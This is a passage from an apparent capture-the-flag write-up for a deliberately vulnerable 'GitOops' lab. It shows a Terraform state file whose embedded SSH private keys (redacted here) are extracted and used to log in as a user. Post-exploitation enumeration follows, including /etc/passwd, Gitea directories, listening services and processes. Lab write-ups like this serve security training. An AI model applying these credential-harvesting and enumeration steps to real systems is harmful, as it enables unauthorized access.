+          },
+          "sensitive_attributes": [],
+          "private": "eyJzY2hlbWFfdmVyc2lvbiI6IjEifQ==",
+          "dependencies": [
+            "tls_private_key.access_key"
+          ]
+        }
+      ]
+    },
+    {
+      "mode": "managed",
+      "type": "aws_route53_record",
+      "name": "gitoops",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 2,
+          "attributes": {
+            "alias": [],
+            "allow_overwrite": null,
+            "cidr_routing_policy": [],
+            "failover_routing_policy": [],
+            "fqdn": "gitoops.local",
+            "geolocation_routing_policy": [],
+            "geoproximity_routing_policy": [],
+            "health_check_id": "",
+            "id": "Z082347525N0U4KNV001M_gitoops.local_A",
+            "latency_routing_policy": [],
+            "multivalue_answer_routing_policy": false,
+            "name": "gitoops.local",
+            "records": [
+              "1.1.1.1"
+            ],
+            "set_identifier": "",
+            "timeouts": null,
+            "ttl": 300,
+            "type": "A",
+            "weighted_routing_policy": [],
+            "zone_id": "Z082347525N0U4KNV001M"
+          },
+          "sensitive_attributes": [],
+          "private": "eyJlMmJmYjczMC1lY2FhLTExZTYtOGY4OC0zNDM2M2JjN2M0YzAiOnsiY3JlYXRlIjoxODAwMDAwMDAwMDAwLCJkZWxldGUiOjE4MDAwMDAwMDAwMDAsInVwZGF0ZSI6MTgwMDAwMDAwMDAwMH0sInNjaGVtYV92ZXJzaW9uIjoiMiJ9",
+          "dependencies": [
+            "aws_instance.gitoops",
+            "aws_key_pair.ssh_key",
+            "aws_security_group.gitoops",
+            "data.aws_ami.ubuntu",
+            "data.aws_route53_zone.public",
+            "data.aws_subnet.subnet",
+            "data.aws_vpc.vpc",
+            "tls_private_key.access_key"
+          ]
+        }
+      ]
+    },
+    {
+      "mode": "managed",
+      "type": "aws_security_group",
+      "name": "gitoops",
+      "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+      "instances": [
+        {
+          "schema_version": 1,
+          "attributes": {
+            "arn": "arn:aws:ec2:us-east-1:0123456789:security-group/sg-0b9913296bc457ed0",
+            "description": "Allow traffic to vmGoat gitoops server",
+            "egress": [
+              {
+                "cidr_blocks": [
+                  "0.0.0.0/0"
+                ],
+                "description": "",
+                "from_port": 0,
+                "ipv6_cidr_blocks": [
+                  "::/0"
+                ],
+                "prefix_list_ids": [],
+                "protocol": "-1",
+                "security_groups": [],
+                "self": false,
+                "to_port": 0
+              }
+            ],
+            "id": "sg-0b9913296bc457ed0",
+            "ingress": [
+              {
+                "cidr_blocks": [
+                  "0.0.0.0/0"
+                ],
+                "description": "HTTP",
+                "from_port": 80,
+                "ipv6_cidr_blocks": [],
+                "prefix_list_ids": [],
+                "protocol": "tcp",
+                "security_groups": [],
+                "self": false,
+                "to_port": 80
+              },
+              {
+                "cidr_blocks": [
+                  "0.0.0.0/0"
+                ],
+                "description": "HTTPS",
+                "from_port": 443,
+                "ipv6_cidr_blocks": [],
+                "prefix_list_ids": [],
+                "protocol": "tcp",
+                "security_groups": [],
+                "self": false,
+                "to_port": 443
+              },
+              {
+                "cidr_blocks": [
+                  "0.0.0.0/0"
+                ],
+                "description": "SSH into server",
+                "from_port": 22,
+                "ipv6_cidr_blocks": [],
+                "prefix_list_ids": [],
+                "protocol": "tcp",
+                "security_groups": [],
+                "self": false,
+                "to_port": 22
+              }
+            ],
+            "name": "gitoops",
+            "name_prefix": "",
+            "owner_id": "0123456789",
+            "revoke_rules_on_delete": false,
+            "tags": {
+              "Name": "gitoops"
+            },
+            "tags_all": {
+              "Name": "gitoops",
+              "project": "gitoops",
+              "terraform": "true"
+            },
+            "timeouts": null,
+            "vpc_id": "vpc-04836164a33a3b273"
+          },
+          "sensitive_attributes": [],
+          "private": "eyJlMmJmYjczMC1lY2FhLTExZTYtOGY4OC0zNDM2M2JjN2M0YzAiOnsiY3JlYXRlIjo2MDAwMDAwMDAwMDAsImRlbGV0ZSI6OTAwMDAwMDAwMDAwfSwic2NoZW1hX3ZlcnNpb24iOiIxIn0=",
+          "dependencies": [
+            "data.aws_vpc.vpc"
+          ]
+        }
+      ]
+    },
+    {
+      "mode": "managed",
+      "type": "tls_private_key",
+      "name": "access_key",
+      "provider": "provider[\"registry.terraform.io/hashicorp/tls\"]",
+      "instances": [
+        {
+          "schema_version": 1,
+          "attributes": {
+            "algorithm": "RSA",
+            "ecdsa_curve": "P224",
+            "id": "7d7900730d3b07f15cc777ffd942f2caf5ad6330",
+            "private_key_openssh": "-----BEGIN OPENSSH PRIVATE KEY----- [REDACTED] -----END OPENSSH PRIVATE KEY-----",
+            "private_key_pem": "-----BEGIN RSA PRIVATE KEY----- [REDACTED] -----END RSA PRIVATE KEY-----",
+            "private_key_pem_pkcs8": "-----BEGIN PRIVATE KEY----- [REDACTED] -----END PRIVATE KEY-----",
+            "public_key_fingerprint_md5": "4b:36:5c:87:c1:4c:5d:65:d7:8c:d4:0b:c3:9b:81:77",
+            "public_key_fingerprint_sha256": "SHA256:6Zsqgy+oRSl7D1Q5q2OWIVtCXWIHa99X/B/VjbVfxOM",
+            "public_key_openssh": "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDDNgvwl0UuWWE/CmNgGoMxYHQnFF+L5D4A6akgGESEXnvwP2wtsdIejoKoLw29l0PcqG9hXY/rH14JgL/m4cpMXn72c3z32vkaAfL+55sNkzG/ytN7rzxD+z31t6cLDulEuhFU8xhfLjwxeuigHMMp/Ex2Kk1nHhrG2oGJr6BXKn0n1TASZOkYwB9imUkEUuT7yRiE4UZA7evX+1RGhrLGz+m4Z3lvV1eeKEahhePnR00tRz+eLMLWlSO2xxlzKHOuMxiwi+WpZWipffEd5X6ZNtYB1f0OVhwHLSp6j9z5/CFvOYCypsYcckVhbykpH/cVtEK3SEhiMzZ4wRNPHDm4Dv4L7uz7WL91hHPWsXJzUzaspVKFR+EgSQ7A4K6AdUH3RtBfLq3EbagdKEfB2NHeAgpGgm1iYcLnNb1j9Q5H/QotWAQd6iRwNzEOL6aDMdv8gBSNrz8T9ma54816WWyLoVroSBFmRTROCkEuec7kPV4e5IgEOqTSZhPGbRzVMjIN9UtZF+G+8bObxmhTsvYnuNzp6Pst3COtRYKZ/ARc0MS1yI9Er1/dkawGmDRVY3v5KmCyhpkgkXs2WWqGbSai+SxDfPAFe5yRxQPpcNNy6BgiN+7NnqgzAq3tfWC1QJ/B2gowuxCmrSNI173IWRKDbQnaQJaOdTLW7cXDXUSndw==\n",
+            "public_key_pem": "-----BEGIN PUBLIC KEY-----\nMIICIjANBgkqhkiG9w0BAQEFAAOCAg8AMIICCgKCAgEAwzYL8JdFLllhPwpjYBqD\nMWB0JxRfi+Q+AOmpIBhEhF578D9sLbHSHo6CqC8NvZdD3KhvYV2P6x9eCYC/5uHK\nTF5+9nN899r5GgHy/uebDZMxv8rTe688Q/s99benCw7pRLoRVPMYXy48MXrooBzD\nKfxMdipNZx4axtqBia+gVyp9J9UwEmTpGMAfYplJBFLk+8kYhOFGQO3r1/tURoay\nxs/puGd5b1dXnihGoYXj50dNLUc/nizC1pUjtscZcyhzrjMYsIvlqWVoqX3xHeV+\nmTbWAdX9DlYcBy0qeo/c+fwhbzmAsqbGHHJFYW8pKR/3FbRCt0hIYjM2eMETTxw5\nuA7+C+7s+1i/dYRz1rFyc1M2rKVShUfhIEkOwOCugHVB90bQXy6txG2oHShHwdjR\n3gIKRoJtYmHC5zW9Y/UOR/0KLVgEHeokcDcxDi+mgzHb/IAUja8/E/ZmuePNells\ni6Fa6EgRZkU0TgpBLnnO5D1eHuSIBDqk0mYTxm0c1TIyDfVLWRfhvvGzm8ZoU7L2\nJ7jc6ej7LdwjrUWCmfwEXNDEtciPRK9f3ZGsBpg0VWN7+SpgsoaZIJF7Nllqhm0m\novksQ3zwBXuckcUD6XDTcugYIjfuzZ6oMwKt7X1gtUCfwdoKMLsQpq0jSNe9yFkS\ng20J2kCWjnUy1u3Fw11Ep3cCAwEAAQ==\n-----END PUBLIC KEY-----\n",
+            "rsa_bits": 4096
+          },
+          "sensitive_attributes": [
+            [
+              {
+                "type": "get_attr",
+                "value": "private_key_pem"
+              }
+            ],
+            [
+              {
+                "type": "get_attr",
+                "value": "private_key_pem_pkcs8"
+              }
+            ],
+            [
+              {
+                "type": "get_attr",
+                "value": "private_key_openssh"
+              }
+            ]
+          ]
+        }
+      ]
+    }
+  ],
+  "check_results": null
+}
+[manthan@manthanbhatt GitOops]$ 
+```
+
+- Found ssh private & public keys
+
+```bash
+"private_key_openssh": 
+"-----BEGIN OPENSSH PRIVATE KEY----- [REDACTED] -----END OPENSSH PRIVATE KEY-----",
+            
+"private_key_pem": 
+"-----BEGIN RSA PRIVATE KEY----- [REDACTED] -----END RSA PRIVATE KEY-----",
+            
+"private_key_pem_pkcs8": 
+"-----BEGIN PRIVATE KEY----- [REDACTED] -----END PRIVATE KEY-----",
+            "public_key_fingerprint_md5": "4b:36:5c:87:c1:4c:5d:65:d7:8c:d4:0b:c3:9b:81:77",
+            "public_key_fingerprint_sha256": "SHA256:6Zsqgy+oRSl7D1Q5q2OWIVtCXWIHa99X/B/VjbVfxOM",
+            
+"public_key_openssh": 
+"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDDNgvwl0UuWWE/CmNgGoMxYHQnFF+L5D4A6akgGESEXnvwP2wtsdIejoKoLw29l0PcqG9hXY/rH14JgL/m4cpMXn72c3z32vkaAfL+55sNkzG/ytN7rzxD+z31t6cLDulEuhFU8xhfLjwxeuigHMMp/Ex2Kk1nHhrG2oGJr6BXKn0n1TASZOkYwB9imUkEUuT7yRiE4UZA7evX+1RGhrLGz+m4Z3lvV1eeKEahhePnR00tRz+eLMLWlSO2xxlzKHOuMxiwi+WpZWipffEd5X6ZNtYB1f0OVhwHLSp6j9z5/CFvOYCypsYcckVhbykpH/cVtEK3SEhiMzZ4wRNPHDm4Dv4L7uz7WL91hHPWsXJzUzaspVKFR+EgSQ7A4K6AdUH3RtBfLq3EbagdKEfB2NHeAgpGgm1iYcLnNb1j9Q5H/QotWAQd6iRwNzEOL6aDMdv8gBSNrz8T9ma54816WWyLoVroSBFmRTROCkEuec7kPV4e5IgEOqTSZhPGbRzVMjIN9UtZF+G+8bObxmhTsvYnuNzp6Pst3COtRYKZ/ARc0MS1yI9Er1/dkawGmDRVY3v5KmCyhpkgkXs2WWqGbSai+SxDfPAFe5yRxQPpcNNy6BgiN+7NnqgzAq3tfWC1QJ/B2gowuxCmrSNI173IWRKDbQnaQJaOdTLW7cXDXUSndw==\n",
+            
+"public_key_pem": 
+"-----BEGIN PUBLIC KEY-----\nMIICIjANBgkqhkiG9w0BAQEFAAOCAg8AMIICCgKCAgEAwzYL8JdFLllhPwpjYBqD\nMWB0JxRfi+Q+AOmpIBhEhF578D9sLbHSHo6CqC8NvZdD3KhvYV2P6x9eCYC/5uHK\nTF5+9nN899r5GgHy/uebDZMxv8rTe688Q/s99benCw7pRLoRVPMYXy48MXrooBzD\nKfxMdipNZx4axtqBia+gVyp9J9UwEmTpGMAfYplJBFLk+8kYhOFGQO3r1/tURoay\nxs/puGd5b1dXnihGoYXj50dNLUc/nizC1pUjtscZcyhzrjMYsIvlqWVoqX3xHeV+\nmTbWAdX9DlYcBy0qeo/c+fwhbzmAsqbGHHJFYW8pKR/3FbRCt0hIYjM2eMETTxw5\nuA7+C+7s+1i/dYRz1rFyc1M2rKVShUfhIEkOwOCugHVB90bQXy6txG2oHShHwdjR\n3gIKRoJtYmHC5zW9Y/UOR/0KLVgEHeokcDcxDi+mgzHb/IAUja8/E/ZmuePNells\ni6Fa6EgRZkU0TgpBLnnO5D1eHuSIBDqk0mYTxm0c1TIyDfVLWRfhvvGzm8ZoU7L2\nJ7jc6ej7LdwjrUWCmfwEXNDEtciPRK9f3ZGsBpg0VWN7+SpgsoaZIJF7Nllqhm0m\novksQ3zwBXuckcUD6XDTcugYIjfuzZ6oMwKt7X1gtUCfwdoKMLsQpq0jSNe9yFkS\ng20J2kCWjnUy1u3Fw11Ep3cCAwEAAQ==\n-----END PUBLIC KEY-----\n",
+```
+
+- Trying any one to login to ssh
+
+```bash
+[manthan@manthanbhatt GitOops]$ vim key.pem
+[manthan@manthanbhatt GitOops]$ cat key.pem 
+-----BEGIN OPENSSH PRIVATE KEY----- [REDACTED] -----END OPENSSH PRIVATE KEY-----
+[manthan@manthanbhatt GitOops]$ chmod 600 key.pem 
+[manthan@manthanbhatt GitOops]$ ssh -i key.pem root@$target
+Load key "key.pem": invalid format
+root@10.1.238.34: Permission denied (publickey).
+[manthan@manthanbhatt GitOops]$ 
+```
+
+- Error was due to `\n` character remove them
+
+```bash
+[manthan@manthanbhatt GitOops]$ vim ida_rsa 
+[manthan@manthanbhatt GitOops]$ cat ida_rsa 
+-----BEGIN OPENSSH PRIVATE KEY-----
+[REDACTED]
+-----END OPENSSH PRIVATE KEY-----
+[manthan@manthanbhatt GitOops]$ chmod 600 ida_rsa
+```
+
+- ssh as `alexis` (Fixed the key using llm)
+
+```bash
+[manthan@manthanbhatt GitOops]$ ssh -i ida_rsa alexis@gitoops.local
+```
+
+![](img/05-ssh-as-alexis.png)
+
+### Got User flag
+
+![](img/06-user-flag-redacted.png)
+
+- Might be helpful
+
+```bash
+alexis@ip-10-1-238-34:~$ ls /usr/src/                                   
+linux-aws-6.14-headers-6.14.0-1015  linux-headers-6.14.0-1015-aws
+alexis@ip-10-1-238-34:~$ 
+
+alexis@ip-10-1-238-34:~$ ls /home/
+alexis  ubuntu
+alexis@ip-10-1-238-34:~$ 
+```
+
+>[!NOTE]
+>Not able to access ubuntu need sudo 
+
+- User details
+```bash
+alexis@ip-10-1-238-34:~$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:996:996:systemd Time Synchronization:/:/usr/sbin/nologin
+dhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false
+messagebus:x:101:101::/nonexistent:/usr/sbin/nologin
+syslog:x:102:102::/nonexistent:/usr/sbin/nologin
+systemd-resolve:x:991:991:systemd Resolver:/:/usr/sbin/nologin
+uuidd:x:103:103::/run/uuidd:/usr/sbin/nologin
+tss:x:104:104:TPM software stack,,,:/var/lib/tpm:/bin/false
+sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
+pollinate:x:106:1::/var/cache/pollinate:/bin/false
+tcpdump:x:107:108::/nonexistent:/usr/sbin/nologin
+landscape:x:108:109::/var/lib/landscape:/usr/sbin/nologin
+fwupd-refresh:x:990:990:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin
+polkitd:x:989:989:User for polkitd:/:/usr/sbin/nologin
+ec2-instance-connect:x:109:65534::/nonexistent:/usr/sbin/nologin
+_chrony:x:110:112:Chrony daemon,,,:/var/lib/chrony:/usr/sbin/nologin
+ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
+gitea:x:999:988:Gitea user:/var/lib/gitea:/bin/false
+alexis:x:1001:1001::/home/alexis:/bin/bash
+alexis@ip-10-1-238-34:~$ 
+```
+
+- Some interesting users `alexis`, `gitea`, `ubuntu` 
+- Checking `gitea`
+
+```bash
+alexis@ip-10-1-238-34:~$ ls -lar /var/lib/gitea/
+total 40
+drwxr-xr-x  3 gitea gitea 4096 Oct 29  2025 repos
+drwxr-xr-x  2 gitea gitea 4096 Nov 26 18:17 log
+drwxr-xr-x  4 gitea gitea 4096 Oct 29  2025 indexers
+drwxr-xr-x 14 gitea gitea 4096 Nov 26 18:17 data
+drwxr-xr-x  5 gitea gitea 4096 Oct 29  2025 custom
+-rw-r--r--  1 gitea gitea  807 Mar 31  2024 .profile
+-rw-r--r--  1 gitea gitea 3771 Mar 31  2024 .bashrc
+-rw-r--r--  1 gitea gitea  220 Mar 31  2024 .bash_logout
+drwxr-xr-x 48 root  root  4096 Nov 23 14:11 ..
+drwxr-xr-x  7 gitea gitea 4096 Oct 29  2025 .
+alexis@ip-10-1-238-34:~$ ls -laR /var/lib/gitea/
+/var/lib/gitea/:
+total 40
+drwxr-xr-x  7 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 48 root  root  4096 Nov 23 14:11 ..
+-rw-r--r--  1 gitea gitea  220 Mar 31  2024 .bash_logout
+-rw-r--r--  1 gitea gitea 3771 Mar 31  2024 .bashrc
+-rw-r--r--  1 gitea gitea  807 Mar 31  2024 .profile
+drwxr-xr-x  5 gitea gitea 4096 Oct 29  2025 custom
+drwxr-xr-x 14 gitea gitea 4096 Nov 26 18:17 data
+drwxr-xr-x  4 gitea gitea 4096 Oct 29  2025 indexers
+drwxr-xr-x  2 gitea gitea 4096 Nov 26 18:17 log
+drwxr-xr-x  3 gitea gitea 4096 Oct 29  2025 repos
+
+/var/lib/gitea/custom:
+total 20
+drwxr-xr-x 5 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 7 gitea gitea 4096 Oct 29  2025 ..
+drwxr-xr-x 2 gitea gitea 4096 Oct 29  2025 https
+drwxr-xr-x 2 gitea gitea 4096 Oct 29  2025 mailer
+drwxr-xr-x 3 root  root  4096 Oct 29  2025 public
+
+/var/lib/gitea/custom/https:
+total 8
+drwxr-xr-x 2 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 5 gitea gitea 4096 Oct 29  2025 ..
+
+/var/lib/gitea/custom/mailer:
+total 8
+drwxr-xr-x 2 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 5 gitea gitea 4096 Oct 29  2025 ..
+
+/var/lib/gitea/custom/public:
+total 12
+drwxr-xr-x 3 root  root  4096 Oct 29  2025 .
+drwxr-xr-x 5 gitea gitea 4096 Oct 29  2025 ..
+drwxr-xr-x 3 root  root  4096 Oct 29  2025 assets
+
+/var/lib/gitea/custom/public/assets:
+total 12
+drwxr-xr-x 3 root root 4096 Oct 29  2025 .
+drwxr-xr-x 3 root root 4096 Oct 29  2025 ..
+drwxr-xr-x 2 root root 4096 Oct 29  2025 img
+
+/var/lib/gitea/custom/public/assets/img:
+total 632
+drwxr-xr-x 2 root root   4096 Oct 29  2025 .
+drwxr-xr-x 3 root root   4096 Oct 29  2025 ..
+-rw-r--r-- 1 root root   3442 Oct 29  2025 favicon.svg
+-rw-r--r-- 1 root root 274409 Sep 29  2025 logo.png
+-rw-r--r-- 1 root root 356511 Oct 29  2025 logo.svg
+
+/var/lib/gitea/data:
+total 2152
+drwxr-xr-x 14 gitea gitea    4096 Nov 26 18:17 .
+drwxr-xr-x  7 gitea gitea    4096 Oct 29  2025 ..
+drwx------  2 gitea gitea    4096 Oct 29  2025 actions_artifacts
+drwx------  2 gitea gitea    4096 Oct 29  2025 actions_log
+drwx------  2 gitea gitea    4096 Oct 29  2025 attachments
+drwx------  3 gitea gitea    4096 Oct 29  2025 avatars
+-rw-------  1 gitea gitea 2142208 Nov 26 18:17 gitea.db
+drwx------  2 gitea gitea    4096 Oct 29  2025 home
+drwx------  2 gitea gitea    4096 Oct 29  2025 jwt
+drwx------  2 gitea gitea    4096 Oct 29  2025 packages
+drwx------  3 gitea gitea    4096 Oct 29  2025 queues
+drwx------  2 gitea gitea    4096 Oct 29  2025 repo-archive
+drwx------  2 gitea gitea    4096 Oct 29  2025 repo-avatars
+drwx------  2 gitea gitea    4096 Oct 29  2025 ssh
+drwx------  2 gitea gitea    4096 Oct 29  2025 tmp
+ls: cannot open directory '/var/lib/gitea/data/actions_artifacts': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/actions_log': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/attachments': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/avatars': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/home': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/jwt': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/packages': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/queues': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/repo-archive': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/repo-avatars': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/ssh': Permission denied
+ls: cannot open directory '/var/lib/gitea/data/tmp': Permission denied
+
+/var/lib/gitea/indexers:
+total 16
+drwxr-xr-x 4 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 7 gitea gitea 4096 Oct 29  2025 ..
+drwx------ 3 gitea gitea 4096 Oct 29  2025 issues.bleve
+drwx------ 2 gitea gitea 4096 Nov 26 18:17 issues.queue
+ls: cannot open directory '/var/lib/gitea/indexers/issues.bleve': Permission denied
+ls: cannot open directory '/var/lib/gitea/indexers/issues.queue': Permission denied
+
+/var/lib/gitea/log:
+total 16
+drwxr-xr-x 2 gitea gitea 4096 Nov 26 18:17 .
+drwxr-xr-x 7 gitea gitea 4096 Oct 29  2025 ..
+-rw------- 1 gitea gitea  664 Nov 26 18:20 gitea.log
+-rw------- 1 gitea gitea 1063 Nov 26 18:17 gitea.log.2026-11-26.001.gz
+
+/var/lib/gitea/repos:
+total 12
+drwxr-xr-x 3 gitea gitea 4096 Oct 29  2025 .
+drwxr-xr-x 7 gitea gitea 4096 Oct 29  2025 ..
+drwx------ 4 gitea gitea 4096 Oct 29  2025 gitcorp
+ls: cannot open directory '/var/lib/gitea/repos/gitcorp': Permission denied
+alexis@ip-10-1-238-34:~$ 
+```
+
+- Need gitea creds to check `/var/lib/gitea/log/gitea.log.2026-11-26.001.gz`
+- More digging around
+- Current running services
+
+```bash
+alexis@ip-10-1-238-34:~$ ss -tlnp
+State       Recv-Q      Send-Q           Local Address:Port           Peer Address:Port      Process      
+LISTEN      0           511                    0.0.0.0:80                  0.0.0.0:*                      
+LISTEN      0           4096                   0.0.0.0:22                  0.0.0.0:*                      
+LISTEN      0           511                    0.0.0.0:443                 0.0.0.0:*                      
+LISTEN      0           4096                127.0.0.54:53                  0.0.0.0:*                      
+LISTEN      0           4096             127.0.0.53%lo:53                  0.0.0.0:*                      
+LISTEN      0           4096                 127.0.0.1:3000                0.0.0.0:*                      
+LISTEN      0           4096                         *:2222                      *:*                      
+LISTEN      0           4096                      [::]:22                     [::]:*                      
+LISTEN      0           4096                         *:4141                      *:*                      
+alexis@ip-10-1-238-34:~$ 
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ ls /opt/
+atlantis
+```
+
+- `atlantis` is terraform PR automation tool (https://www.runatlantis.io/)
+
+```bash
+alexis@ip-10-1-238-34:~$ ps aux                                                                                                                                                                                     
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1  0.2  0.6  22104 13272 ?        Ss   12:07   0:01 /sbin/init
+root           2  0.0  0.0      0     0 ?        S    12:07   0:00 [kthreadd]
+root           3  0.0  0.0      0     0 ?        S    12:07   0:00 [pool_workqueue_release]
+root           4  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-rcu_gp]
+root           5  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-sync_wq]
+root           6  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kvfree_rcu_reclaim]
+root           7  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-slub_flushwq]
+root           8  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-netns]
+root           9  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/0:0-events]
+root          10  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/0:1-cgroup_destroy]
+root          11  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/0:0H-events_highpri]
+root          12  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/u8:0-events_power_efficient]
+root          13  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-mm_percpu_wq]
+root          14  0.0  0.0      0     0 ?        I    12:07   0:00 [rcu_tasks_rude_kthread]
+root          15  0.0  0.0      0     0 ?        I    12:07   0:00 [rcu_tasks_trace_kthread]
+root          16  0.0  0.0      0     0 ?        S    12:07   0:00 [ksoftirqd/0]
+root          17  0.0  0.0      0     0 ?        I    12:07   0:00 [rcu_sched]
+root          18  0.0  0.0      0     0 ?        S    12:07   0:00 [rcu_exp_par_gp_kthread_worker/0]
+root          19  0.0  0.0      0     0 ?        S    12:07   0:00 [rcu_exp_gp_kthread_worker]
+root          20  0.0  0.0      0     0 ?        S    12:07   0:00 [migration/0]
+root          21  0.0  0.0      0     0 ?        S    12:07   0:00 [idle_inject/0]
+root          22  0.0  0.0      0     0 ?        S    12:07   0:00 [cpuhp/0]
+root          23  0.0  0.0      0     0 ?        S    12:07   0:00 [cpuhp/1]
+root          24  0.0  0.0      0     0 ?        S    12:07   0:00 [idle_inject/1]
+root          25  0.0  0.0      0     0 ?        S    12:07   0:00 [migration/1]
+root          26  0.0  0.0      0     0 ?        S    12:07   0:00 [ksoftirqd/1]
+root          28  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/1:0H-events_highpri]
+root          29  0.0  0.0      0     0 ?        S    12:07   0:00 [kdevtmpfs]
+root          30  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-inet_frag_wq]
+root          31  0.0  0.0      0     0 ?        S    12:07   0:00 [kauditd]
+root          32  0.0  0.0      0     0 ?        S    12:07   0:00 [khungtaskd]
+root          33  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/u8:1-events_unbound]
+root          34  0.0  0.0      0     0 ?        S    12:07   0:00 [oom_reaper]
+root          35  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/u8:2-events_unbound]
+root          36  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-writeback]
+root          37  0.0  0.0      0     0 ?        S    12:07   0:00 [kcompactd0]
+root          38  0.0  0.0      0     0 ?        SN   12:07   0:00 [ksmd]
+root          39  0.0  0.0      0     0 ?        SN   12:07   0:00 [khugepaged]
+root          40  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kintegrityd]
+root          41  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kblockd]
+root          42  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-blkcg_punt_bio]
+root          43  0.0  0.0      0     0 ?        S    12:07   0:00 [irq/9-acpi]
+root          44  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/1:1-cgroup_destroy]
+root          45  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-tpm_dev_wq]
+root          46  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-ata_sff]
+root          47  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-md]
+root          48  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-md_bitmap]
+root          49  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-edac-poller]
+root          50  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-devfreq_wq]
+root          51  0.0  0.0      0     0 ?        S    12:07   0:00 [watchdogd]
+root          52  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/1:1H-kblockd]
+root          53  0.0  0.0      0     0 ?        S    12:07   0:00 [kswapd0]
+root          54  0.0  0.0      0     0 ?        S    12:07   0:00 [ecryptfs-kthread]
+root          55  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kthrotld]
+root          56  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-acpi_thermal_pm]
+root          57  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-nvme-wq]
+root          58  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-nvme-reset-wq]
+root          59  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-nvme-delete-wq]
+root          60  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-nvme-auth-wq]
+root          62  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/1:2-events]
+root          63  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-mld]
+root          64  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/0:1H-kblockd]
+root          65  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-ipv6_addrconf]
+root          72  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kstrp]
+root          74  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/u9:0]
+root          87  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-charger_manager]
+root          88  0.0  0.0      0     0 ?        S    12:07   0:00 [jbd2/nvme0n1p1-8]
+root          89  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-ext4-rsv-conversion]
+root         123  0.0  0.0      0     0 ?        S    12:07   0:00 [psimon]
